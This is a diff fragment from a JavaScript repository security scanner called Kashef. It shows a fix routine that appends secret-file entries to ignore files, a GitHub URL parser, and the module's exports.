+      result.set(file, (t.endsWith('\n') ? t : t + '\n') + add2.join(''));
+    }
+    for (const [file, lines] of ensures) {
+      const t = cur(file);
+      const have = new Set(t.split(/\r?\n/).map(l => l.trim().replace(/^\//, '')));
+      const add2 = lines.filter(l => !have.has(l));
+      if (!add2.length) continue;
+      result.set(file, (t && !t.endsWith('\n') ? t + '\n' : t) + (t ? '\n' : '') + '# أضافها RADAR — ملفات سرية\n' + add2.join('\n') + '\n');
+    }
+    return { changes: result, skipped };
+  }
+
+  function parseRepoInput(input) {
+    const s = String(input || '').trim().replace(/\.git$/, '').replace(/\/+$/, '');
+    let m = s.match(/^(?:https?:\/\/)?(?:www\.)?github\.com\/([\w.-]+)\/([\w.-]+)(?:\/(?:tree|blob)\/([^/]+)(?:\/(.*))?)?$/i);
+    if (m) return { owner: m[1], repo: m[2], ref: m[3] ? decodeURIComponent(m[3]) : null, sub: m[4] ? decodeURIComponent(m[4]) : '' };
+    m = s.match(/^([\w.-]+)\/([\w.-]+)$/);
+    if (m) return { owner: m[1], repo: m[2], ref: null, sub: '' };
+    m = s.match(/^git@github\.com:([\w.-]+)\/([\w.-]+)$/);
+    if (m) return { owner: m[1], repo: m[2], ref: null, sub: '' };
+    return null;
+  }
+
+  const ruleById = id => id === OBF.id ? OBF : RULES.find(r => r.id === id) || FILE_RULES.find(r => r.id === id);
+  return { VERSION, SEV, SEV_ORDER, CATS, RULES, FILE_RULES, ruleById, shouldFetch, scanFile, scanPaths, detectPlatforms,
+    parseDeps, osvSeverity, fixedVersion, depBumpFix, cmpVer, score, applyFixes, parseRepoInput, isTestPath, mask };
+})();
+if (typeof module !== 'undefined') module.exports = Kashef;
